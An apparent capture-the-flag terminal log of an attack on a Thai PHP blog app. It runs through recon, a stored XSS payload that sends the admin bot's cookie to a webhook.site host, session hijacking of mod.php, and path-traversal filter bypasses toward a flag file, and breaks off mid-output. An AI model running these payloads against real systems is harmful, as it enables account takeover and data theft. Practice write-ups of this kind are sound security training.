@@ -1,0 +1,938 @@
+=== RECON PHASE ===
+
+[winternight@WinterNight01 ~]$ nmap -p- --min-rate 5000 157.85.110.73
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-04-27 21:06 +0700
+Nmap scan report for 157.85.110.73
+Host is up (0.0089s latency).
+Not shown: 65533 filtered tcp ports (no-response)
+PORT   STATE SERVICE
+22/tcp open  ssh
+80/tcp open  http
+
+Nmap done: 1 IP address (1 host up) scanned in 26.90 seconds
+[winternight@WinterNight01 ~]$ nmap -sV -p 80,443,8080 157.85.110.73
+Starting Nmap 7.99 ( https://nmap.org ) at 2026-04-27 21:07 +0700
+Nmap scan report for 157.85.110.73
+Host is up (0.0074s latency).
+
+PORT     STATE    SERVICE    VERSION
+80/tcp   open     http       nginx 1.24.0 (Ubuntu)
+443/tcp  filtered https
+8080/tcp filtered http-proxy
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 7.96 seconds
+=====================================================================
+[winternight@WinterNight01 ~]$ curl -s http://157.85.110.73/ | less
+-> we can see it's a jQuery frontend that talks to backend PHP files. 
+   We can already spot:
+    logout.php
+    login.php (via checkAuth())
+    register.php
+    Some post rendering system with search and category filter
+    
+=====================================================================
+
+[winternight@WinterNight01 ~]$ ls /usr/share/seclists/Discovery/Web-Content/
+ActiveDirectory-small.txt                               quickhits.txt
+AdobeXML.fuzz.txt                                       raft-large-directories-lowercase.txt
+api                                                     raft-large-directories.txt
+big.txt                                                 raft-large-extensions-lowercase.txt
+burp-parameter-names.txt                                raft-large-extensions.txt
+BurpSuite-ParamMiner                                    raft-large-files-lowercase.txt
+CMS                                                     raft-large-files.txt
+coldfusion.txt                                          raft-large-words-lowercase.txt
+combined_directories.txt                                raft-large-words.txt
+combined_words.txt                                      raft-medium-directories-lowercase.txt
+common-api-endpoints-mazen160.txt                       raft-medium-directories.txt
+Common-DB-Backups.txt                                   raft-medium-extensions-lowercase.txt
+common_directories.txt                                  raft-medium-extensions.txt
+common_pt-br.txt                                        raft-medium-files-lowercase.txt
+common.txt                                              raft-medium-files.txt
+default-web-root-directory-linux.txt                    raft-medium-words-lowercase.txt
+default-web-root-directory-windows.txt                  raft-medium-words.txt
+DirBuster-2007_directory-list-2.3-big.txt               raft-small-directories-lowercase.txt
+DirBuster-2007_directory-list-2.3-medium.txt            raft-small-directories.txt
+DirBuster-2007_directory-list-2.3-small.txt             raft-small-extensions-lowercase.txt
+DirBuster-2007_directory-list-lowercase-2.3-big.txt     raft-small-extensions.txt
+DirBuster-2007_directory-list-lowercase-2.3-medium.txt  raft-small-files-lowercase.txt
+DirBuster-2007_directory-list-lowercase-2.3-small.txt   raft-small-files.txt
+domino-dirs-coldfusion39.txt                            raft-small-words-lowercase.txt
+domino-endpoints-coldfusion39.txt                       raft-small-words.txt
+Domino-Hunter                                           README.md
+dsstorewordlist.txt                                     reverse-proxy-inconsistencies.txt
+dutch                                                   Roundcube-123.txt
+File-Extensions-Universal-SVNDigger-Project             rssfeed-files.txt
+graphql.txt                                             sap-analytics-cloud.txt
+hashicorp-consul-api.txt                                SAP-NetWeaver.txt
+hashicorp-vault.txt                                     Service-Specific
+JavaScript-Miners.txt                                   SOAP-functions.txt
+JavaServlets-Common.fuzz.txt                            tftp.fuzz.txt
+LEGACY-SERVICES                                         trickest-robots-disallowed-wordlists
+LinuxFileList.txt                                       UnixDotfiles.fuzz.txt
+Logins.fuzz.txt                                         uri-from-top-55-most-popular-apps.txt
+mcp-server.txt                                          url-params_from-top-55-most-popular-apps.txt
+Microsoft-Frontpage.txt                                 URLs
+netware.txt                                             versioning_metafiles.txt
+ntlm-directories.txt                                    vulnerability-scan_j2ee-websites_WEB-INF.txt
+oauth-oidc-scopes.txt                                   web-all-content-types.txt
+Oracle9i.fuzz.txt                                       web-extensions-big.txt
+OracleAppServer.fuzz.txt                                web-extensions.txt
+Passwords.fuzz.txt                                      web-mutations.txt
+Programming-Language-Specific                           Web-Servers
+Proxy-Auto-Configuration-Files.txt                      wso2-enterprise-integrator.txt
+Public-Source-Repo-Issues.json
+[winternight@WinterNight01 ~]$ ffuf -u http://157.85.110.73/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -e .php -fc 404
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://157.85.110.73/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/common.txt
+ :: Extensions       : .php
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response status: 404
+________________________________________________
+
+docs                    [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 12ms]
+index.php               [Status: 200, Size: 13168, Words: 3262, Lines: 513, Duration: 9ms]
+index.php               [Status: 200, Size: 13168, Words: 3262, Lines: 513, Duration: 12ms]
+login.php               [Status: 200, Size: 134, Words: 4, Lines: 1, Duration: 12ms]
+logout.php              [Status: 200, Size: 20, Words: 1, Lines: 1, Duration: 7ms]
+mod.php                 [Status: 302, Size: 0, Words: 1, Lines: 1, Duration: 11ms]
+register.php            [Status: 200, Size: 127, Words: 1, Lines: 1, Duration: 15ms]
+:: Progress: [9502/9502] :: Job [1/1] :: 781 req/sec :: Duration: [0:00:03] :: Errors: 0 ::
+[winternight@WinterNight01 ~]$ ffuf -u http://157.85.110.73/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt -fc 404
+
+                                                                                                                                                   /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://157.85.110.73/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response status: 404
+________________________________________________
+
+login.php               [Status: 200, Size: 134, Words: 4, Lines: 1, Duration: 11ms]
+index.php               [Status: 200, Size: 13168, Words: 3262, Lines: 513, Duration: 10ms]
+register.php            [Status: 200, Size: 127, Words: 1, Lines: 1, Duration: 11ms]
+logout.php              [Status: 200, Size: 20, Words: 1, Lines: 1, Duration: 10ms]
+.                       [Status: 200, Size: 13168, Words: 3262, Lines: 513, Duration: 8ms]
+mod.php                 [Status: 302, Size: 0, Words: 1, Lines: 1, Duration: 9ms]
+add_post.php            [Status: 200, Size: 127, Words: 1, Lines: 1, Duration: 13ms]
+:: Progress: [17129/17129] :: Job [1/1] :: 784 req/sec :: Duration: [0:00:05] :: Errors: 0 ::
+[winternight@WinterNight01 ~]$ ffuf -u http://157.85.110.73/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -e .php -fc 404 -mc 200,302,301
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://157.85.110.73/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/common.txt
+ :: Extensions       : .php
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200,302,301
+ :: Filter           : Response status: 404
+________________________________________________
+
+docs                    [Status: 301, Size: 178, Words: 6, Lines: 8, Duration: 7ms]
+index.php               [Status: 200, Size: 13168, Words: 3262, Lines: 513, Duration: 10ms]
+index.php               [Status: 200, Size: 13168, Words: 3262, Lines: 513, Duration: 10ms]
+login.php               [Status: 200, Size: 134, Words: 4, Lines: 1, Duration: 10ms]
+logout.php              [Status: 200, Size: 20, Words: 1, Lines: 1, Duration: 9ms]
+mod.php                 [Status: 302, Size: 0, Words: 1, Lines: 1, Duration: 14ms]
+register.php            [Status: 200, Size: 127, Words: 1, Lines: 1, Duration: 8ms]
+:: Progress: [9502/9502] :: Job [1/1] :: 724 req/sec :: Duration: [0:00:02] :: Errors: 0 ::
+[winternight@WinterNight01 ~]$
+
+=====================================================================
+
+[winternight@WinterNight01 ~]$ curl -s http://157.85.110.73/docs/
+<html>
+<head><title>403 Forbidden</title></head>
+<body>
+<center><h1>403 Forbidden</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ ffuf -u http://157.85.110.73/docs/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -e .php,.txt,.md -fc 404
+
+        /'___\  /'___\           /'___\
+       /\ \__/ /\ \__/  __  __  /\ \__/
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/
+         \ \_\   \ \_\  \ \____/  \ \_\
+          \/_/    \/_/   \/___/    \/_/
+
+       v2.1.0-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://157.85.110.73/docs/FUZZ
+ :: Wordlist         : FUZZ: /usr/share/seclists/Discovery/Web-Content/common.txt
+ :: Extensions       : .php .txt .md
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 40
+ :: Matcher          : Response status: 200-299,301,302,307,401,403,405,500
+ :: Filter           : Response status: 404
+________________________________________________
+
+note.txt                [Status: 200, Size: 157, Words: 26, Lines: 6, Duration: 9ms]
+:: Progress: [19004/19004] :: Job [1/1] :: 732 req/sec :: Duration: [0:00:06] :: Errors: 0 ::
+[winternight@WinterNight01 ~]$
+
+=== END RECON PHASE ===
+
+=== REGISTER&LOGIN PHASE ===
+
+[winternight@WinterNight01 ~]$ curl -s -c cookies.txt -X POST http://157.85.110.73/register.php \
+  -d "username=winternight&password=123456"
+{"status":"success"}
+[winternight@WinterNight01 ~]$ curl -s -c cookies.txt -b cookies.txt -X POST http://157.85.110.73/login.php \
+  -d "username=winternight&password=123456"
+{"status":"success","role":"user","username":"winternight"}
+[winternight@WinterNight01 ~]$ cat cookies.txt
+# Netscape HTTP Cookie File
+# https://curl.se/docs/http-cookies.html
+# This file was generated by libcurl! Edit at your own risk.
+
+157.85.110.73   FALSE   /       FALSE   0       PHPSESSID       klo3oc2642pese725bfhosdb0t
+[winternight@WinterNight01 ~]$
+
+=============================================
+
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -L http://157.85.110.73/mod.php
+403 Forbidden
+[winternight@WinterNight01 ~]$
+
+=============================================
+
+[winternight@WinterNight01 ~]$ curl -s http://157.85.110.73/docs/note.txt
+To Mod,
+
+We have updated the function, but it has not yet undergone a pentest.
+
+Please review the mod.php file again — I’ve placed it in /var/www/html.
+[winternight@WinterNight01 ~]$
+
+=============================================
+
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt http://157.85.110.73/index.php | grep -i "ajax\|fetch\|post\|\.php"
+    .post {
+    .post-list {
+    .post-cover {
+    .post-body {
+    .post-meta {
+    .post h3 {
+    .post p {
+    .post-actions {
+          <form id="postForm">
+          <div id="postList" class="post-list"></div>
+    let allPosts = [];
+      $.get("check_auth.php", function(res) {
+            window.location.href = "mod.php";
+          loadPosts();
+    function loadPosts() {
+      $.get("get_post.php", function(posts) {
+        allPosts = posts;
+        renderPosts();
+    function renderPosts() {
+      const filtered = allPosts.filter(function(post) {
+        const text = `${post.title} ${post.author} ${post.content}`.toLowerCase();
+        return text.includes(keyword) && (category === "all" || post.category === category);
+      $("#postList").empty();
+      filtered.forEach(function(post) {
+        const initials = post.title.substring(0, 2).toUpperCase();
+        const date = new Date(post.created_at).toLocaleDateString("th-TH");
+          <article class="post" data-id="${post.id}">
+            <div class="post-cover">${initials}</div>
+            <div class="post-body">
+              <div class="post-meta">
+                <span class="tag">${post.category}</span>
+                <span>โดย ${post.author}</span>
+              <div class="post-actions">
+                <span>💗 ${post.likes}</span>
+        card.find(".title").text(post.title);
+        card.find(".content").html(post.content);
+        $("#postList").append(card);
+    $("#postForm").on("submit", function(e) {
+      $.post("add_post.php", {
+          $("#postForm")[0].reset();
+          loadPosts();
+    $("#postList").on("click", ".deleteBtn", function() {
+      const id = $(this).closest(".post").data("id");
+      $.post("del_post.php", { id }, function(res) {
+        loadPosts();
+    $("#postList").on("click", ".likeBtn", function() {
+      const id = $(this).closest(".post").data("id");
+      $.post("like_post.php", { id }, function(res) {
+        loadPosts();
+      $.post("login.php", {
+      $.post("register.php", {
+      $.get("logout.php", function() {
+    $("#searchInput, #filterCategory").on("input change", renderPosts);
+[winternight@WinterNight01 ~]$ curl -v -b cookies.txt http://157.85.110.73/mod.php 2>&1 | grep -i "location\|302\|403"
+< HTTP/1.1 403 Forbidden
+403 Forbidden
+[winternight@WinterNight01 ~]$
+
+=================================================
+
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt http://157.85.110.73/index.php | grep -o '"[^"]*\.php[^"]*"'
+"check_auth.php"
+"mod.php"
+"get_post.php"
+"add_post.php"
+"del_post.php"
+"like_post.php"
+"login.php"
+"register.php"
+"logout.php"
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/post.php \
+  -d "title=hello&content=world&category=test"
+<html>
+<head><title>404 Not Found</title></head>
+<body>
+<center><h1>404 Not Found</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/post.php \
+  -H "Content-Type: application/json" \
+  -d '{"title":"hello","content":"world","category":"test"}'
+<html>
+<head><title>404 Not Found</title></head>
+<body>
+<center><h1>404 Not Found</h1></center>
+<hr><center>nginx/1.24.0 (Ubuntu)</center>
+</body>
+</html>
+[winternight@WinterNight01 ~]$ curl -s http://157.85.110.73/index.php | grep -A5 -i "post\|submit\|category"
+    .post {
+      background: #fff;
+      border-radius: 18px;
+      box-shadow: 0 12px 30px rgba(15, 23, 42, 0.08);
+      overflow: hidden;
+    }
+--
+    .post-list {
+      display: grid;
+      gap: 18px;
+    }
+
+    .post-cover {
+      height: 170px;
+      background: linear-gradient(135deg, #60a5fa, #a78bfa);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+--
+    .post-body {
+      padding: 22px;
+    }
+
+    .post-meta {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+      margin-bottom: 10px;
+      font-size: 13px;
+--
+    .post h3 {
+      font-size: 24px;
+      margin-bottom: 8px;
+      color: #111827;
+    }
+
+    .post p {
+      color: #4b5563;
+      white-space: pre-line;
+    }
+
+    .post-actions {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 12px;
+      margin-top: 18px;
+--
+          <form id="postForm">
+            <label>หัวข้อโพสต์</label>
+            <input id="title" type="text" placeholder="ตั้งชื่อบทความของคุณ" required>
+
+            <label>หมวดหมู่</label>
+            <select id="category">
+              <option value="ทั่วไป">ทั่วไป</option>
+              <option value="เทคโนโลยี">เทคโนโลยี</option>
+              <option value="ไลฟ์สไตล์">ไลฟ์สไตล์</option>
+              <option value="ความรู้">ความรู้</option>
+              <option value="ประกาศ">ประกาศ</option>
+--
+            <button class="btn btn-primary" type="submit">เผยแพร่โพสต์</button>
+          </form>
+        </section>
+
+        <section>
+          <div class="toolbar">
+--
+            <select id="filterCategory">
+              <option value="all">ทุกหมวดหมู่</option>
+              <option value="ทั่วไป">ทั่วไป</option>
+              <option value="เทคโนโลยี">เทคโนโลยี</option>
+              <option value="ไลฟ์สไตล์">ไลฟ์สไตล์</option>
+              <option value="ความรู้">ความรู้</option>
+--
+          <div id="postList" class="post-list"></div>
+        </section>
+      </div>
+    </section>
+  </main>
+
+--
+    let allPosts = [];
+
+    function checkAuth() {                                                                                                                       $.get("check_auth.php", function(res) {
+        if (res.logged_in) {
+          const params = new URLSearchParams(window.location.search);
+--
+          loadPosts();
+        } else {
+          $("#authBox").show();
+          $("#app").hide();
+        }
+      }, "json");
+--
+    function loadPosts() {
+      $.get("get_post.php", function(posts) {
+        allPosts = posts;
+        renderPosts();
+      }, "json");
+    }
+
+    function renderPosts() {
+      const keyword = $("#searchInput").val().toLowerCase();
+      const category = $("#filterCategory").val();
+
+      const filtered = allPosts.filter(function(post) {
+        const text = `${post.title} ${post.author} ${post.content}`.toLowerCase();
+        return text.includes(keyword) && (category === "all" || post.category === category);
+      });
+
+      $("#postList").empty();
+
+      if (filtered.length === 0) {
+        $("#emptyState").show();
+        return;
+      }
+--
+      filtered.forEach(function(post) {
+        const initials = post.title.substring(0, 2).toUpperCase();
+        const date = new Date(post.created_at).toLocaleDateString("th-TH");
+
+        const card = $(`
+          <article class="post" data-id="${post.id}">
+            <div class="post-cover">${initials}</div>
+
+            <div class="post-body">
+              <div class="post-meta">
+                <span class="tag">${post.category}</span>
+                <span>โดย ${post.author}</span>
+                <span>•</span>
+                <span>${date}</span>
+              </div>
+
+              <h3 class="title"></h3>
+--
+              <div class="post-actions">
+                <button class="btn btn-light likeBtn">ถูกใจ</button>
+                <span>💗 ${post.likes}</span>
+                <button class="btn btn-danger deleteBtn">ลบ</button>
+              </div>
+            </div>
+          </article>
+        `);
+--
+        card.find(".title").text(post.title);
+        card.find(".content").html(post.content);
+
+        $("#postList").append(card);
+      });
+    }
+
+    $("#postForm").on("submit", function(e) {
+      e.preventDefault();
+
+      $.post("add_post.php", {
+        title: $("#title").val(),
+        category: $("#category").val(),
+        content: $("#content").val()
+      }, function(res) {
+        if (res.status === "success") {
+          $("#postForm")[0].reset();
+          loadPosts();
+        } else {
+          alert(res.message);
+        }
+      }, "json");
+    });
+--
+    $("#postList").on("click", ".deleteBtn", function() {
+      const id = $(this).closest(".post").data("id");
+
+      $.post("del_post.php", { id }, function(res) {
+        loadPosts();
+      }, "json");
+    });
+
+    $("#postList").on("click", ".likeBtn", function() {
+      const id = $(this).closest(".post").data("id");
+
+      $.post("like_post.php", { id }, function(res) {
+        loadPosts();
+      }, "json");
+    });
+
+    $("#loginBtn").on("click", function() {
+      $.post("login.php", {
+        username: $("#authUsername").val(),
+        password: $("#authPassword").val()
+      }, function(res) {
+        if (res.status === "success") {
+          checkAuth();
+--
+      $.post("register.php", {
+        username: $("#authUsername").val(),
+        password: $("#authPassword").val()
+      }, function(res) {
+        if (res.status === "success") {
+          alert("สมัครสมาชิกสำเร็จ กรุณาเข้าสู่ระบบ");
+--
+    $("#searchInput, #filterCategory").on("input change", renderPosts);
+
+    $("#switchToRegister").on("click", showRegister);
+    $("#switchToLogin").on("click", showLogin);
+
+    function showRegister() {
+[winternight@WinterNight01 ~]$
+
+==========================================================
+
+Perfect! Now we can see everything clearly. The post endpoint is add_post.php and the fields are:
+
+title — หัวข้อโพสต์
+category — หมวดหมู่ (the vulnerable field!)
+content — content
+
+-----------------------------------
+
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/add_post.php \
+  -d "title=hello&category=ทั่วไป&content=world"
+{"status":"success"}
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt http://157.85.110.73/get_post.php | python3 -m json.tool
+[
+    {
+        "id": 357,
+        "author": "winternight",
+        "title": "hello",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 21:45:59",
+        "user_id": 2487
+    },
+    {
+        "id": 355,
+        "author": "winternight",
+        "title": "test3",
+        "category": "<img src=x>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:59:30",
+        "user_id": 2487
+    },
+    {
+        "id": 354,
+        "author": "winternight",
+        "title": "test2",
+        "category": "<test>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:56:42",
+        "user_id": 2487
+    },
+    {
+        "id": 353,
+        "author": "winternight",
+        "title": "hello",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:56:22",
+        "user_id": 2487
+    }
+]
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/add_post.php \
+  -d "title=test2&category=<test>&content=world"
+{"status":"success"}
+[winternight@WinterNight01 ~]$
+
+==========================================
+
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt http://157.85.110.73/get_post.php | python3 -m json.tool
+[
+    {
+        "id": 358,
+        "author": "winternight",
+        "title": "test2",
+        "category": "<test>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 21:46:31",
+        "user_id": 2487
+    },
+    {
+        "id": 357,
+        "author": "winternight",
+        "title": "hello",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 21:45:59",
+        "user_id": 2487
+    },
+    {
+        "id": 355,
+        "author": "winternight",
+        "title": "test3",
+        "category": "<img src=x>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:59:30",
+        "user_id": 2487
+    },
+    {
+        "id": 354,
+        "author": "winternight",
+        "title": "test2",
+        "category": "<test>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:56:42",
+        "user_id": 2487
+    },
+    {
+        "id": 353,
+        "author": "winternight",
+        "title": "hello",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:56:22",
+        "user_id": 2487
+    }
+]
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/add_post.php \
+  -d "title=test3&category=<img src=x>&content=world"
+{"status":"success"}
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt http://157.85.110.73/get_post.php | python3 -m json.tool
+[
+    {
+        "id": 359,
+        "author": "winternight",
+        "title": "test3",
+        "category": "<img src=x>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 21:47:43",
+        "user_id": 2487
+    },
+    {
+        "id": 358,
+        "author": "winternight",
+        "title": "test2",
+        "category": "<test>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 21:46:31",
+        "user_id": 2487
+    },
+    {
+        "id": 357,
+        "author": "winternight",
+        "title": "hello",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 21:45:59",
+        "user_id": 2487
+    },
+    {
+        "id": 355,
+        "author": "winternight",
+        "title": "test3",
+        "category": "<img src=x>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:59:30",
+        "user_id": 2487
+    },
+    {
+        "id": 354,
+        "author": "winternight",
+        "title": "test2",
+        "category": "<test>",
+        "content": "world",
+        "likes": 0,
+        "created_at": "2026-04-27 20:56:42",
+        "user_id": 2487
+    },
+    {
+        "id": 353,
+        "author": "winternight",
+        "title": "hello",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "content": "world",                                                                                                                        "likes": 0,
+        "created_at": "2026-04-27 20:56:22",
+        "user_id": 2487
+    }
+]
+[winternight@WinterNight01 ~]$
+
+=== END REGISTER&LOGIN PHASE ===
+
+=== PAYLOAD PHASE ===
+
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/add_post.php \
+  --data-urlencode "category=<img src=x onerror=this.src='https://webhook.site/ecb2370d-9a39-4207-b34e-f7bd18778c80?c='+document.cookie>" \
+  -d "title=xsstest&content=test"
+{"status":"error","message":"กรุณาเข้าสู่ระบบ"}
+[winternight@WinterNight01 ~]$ curl -s -c cookies.txt -b cookies.txt -X POST http://157.85.110.73/login.php \
+  -d "username=winternight&password=123456"
+{"status":"success","role":"user","username":"winternight"}
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt -X POST http://157.85.110.73/add_post.php \
+  --data-urlencode "category=<img src=x onerror=this.src='https://webhook.site/ecb2370d-9a39-4207-b34e-f7bd18778c80?c='+document.cookie>" \
+  -d "title=xsstest&content=test"
+{"status":"success"}
+[winternight@WinterNight01 ~]$ curl -s -b cookies.txt http://157.85.110.73/get_post.php | python3 -m json.tool | grep category
+        "category": "<img src=x onerror=this.src='https://webhook.site/ecb2370d-9a39-4207-b34e-f7bd18778c80?c='+document.cookie>",
+        "category": "<img src=x>",
+        "category": "<test>",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+        "category": "<img src=x>",
+        "category": "<test>",
+        "category": "\u0e17\u0e31\u0e48\u0e27\u0e44\u0e1b",
+[winternight@WinterNight01 ~]$
+
+-> In webhook.site we get 'PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h user-agent: HeadlessChrome (confirms it's a bot)' -> That's admin bot IPs
+
+==========================================================================
+
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" http://157.85.110.73/mod.php
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <title>Mod Document Viewer</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #f4f6fb;
+            padding: 40px;
+        }
+        .box {
+            background: white;
+            padding: 24px;
+            border-radius: 16px;
+            max-width: 900px;
+            margin: auto;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 12px 0;
+        }
+        button {
+            padding: 12px 18px;
+            background: #111827;
+            color: white;
+            border: 0;
+            border-radius: 8px;
+        }
+        a {
+            display: block;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+<div class="box">
+    <h1>Mod Document Viewer</h1>
+    <p>ผู้ใช้: cozy | Role: mod</p>
+
+
+    <h3>ไฟล์ตัวอย่าง</h3>
+    <a href="?file=note.txt" style="text-decoration: none;">📄 note.txt</a>
+</div>
+</body>
+</html>
+[winternight@WinterNight01 ~]$
+
+==============================================
+
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" "http://157.85.110.73/mod.php?file=note.txt"
+To Mod,
+
+We have updated the function, but it has not yet undergone a pentest.
+
+Please review the mod.php file again — I’ve placed it in /var/www/html.
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" "http://157.85.110.73/mod.php?file=../../../tmp/flag.txt"
+Blocked keyword
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" "http://157.85.110.73/mod.php?file=....//....//....//tmp/flag.txt"
+Blocked keyword
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" "http://157.85.110.73/mod.php?file=....//....//....//tmp/FLag.txt"
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <title>Mod Document Viewer</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #f4f6fb;
+            padding: 40px;
+        }
+        .box {
+            background: white;
+            padding: 24px;
+            border-radius: 16px;
+            max-width: 900px;
+            margin: auto;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 12px 0;
+        }
+        button {
+            padding: 12px 18px;
+            background: #111827;
+            color: white;
+            border: 0;
+            border-radius: 8px;
+        }
+        a {
+            display: block;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+<div class="box">
+    <h1>Mod Document Viewer</h1>
+    <p>ผู้ใช้: cozy | Role: mod</p>
+
+            <p style="color:red;">ไม่พบไฟล์.../.../.../tmp/flag.txt</p>
+
+    <h3>ไฟล์ตัวอย่าง</h3>
+    <a href="?file=note.txt" style="text-decoration: none;">📄 note.txt</a>
+</div>
+</body>
+</html>
+[winternight@WinterNight01 ~]$
+
+=====================================================
+
+[winternight@WinterNight01 ~]$ curl -s -b "PHPSESSID=6jvfgvbkhrv90rdn8i97ar2h3h" "http://157.85.110.73/mod.php?file=..%2F..%2F..%2Ftmp%2FFLag.txt"
+<!DOCTYPE html>
+<html lang="th">
+<head>
+    <meta charset="UTF-8">
+    <title>Mod Document Viewer</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #f4f6fb;
+            padding: 40px;
+        }
+        .box {
+            background: white;
+            padding: 24px;
+            border-radius: 16px;
+            max-width: 900px;
+            margin: auto;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin: 12px 0;
+        }
+        button {
+            padding: 12px 18px;
+            background: #111827;
+            color: white;
+            border: 0;
+            border-radius: 8px;
+        }
+        a {
+            display: block;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+<div class="box">
+    <h1>Mod Document Viewer</h1>
+    <p>ผู้ใช้: cozy | Role: mod</p>
+
+            <p style="color:red;">ไม่พบไฟล์...tmp/flag.txt</p>
+
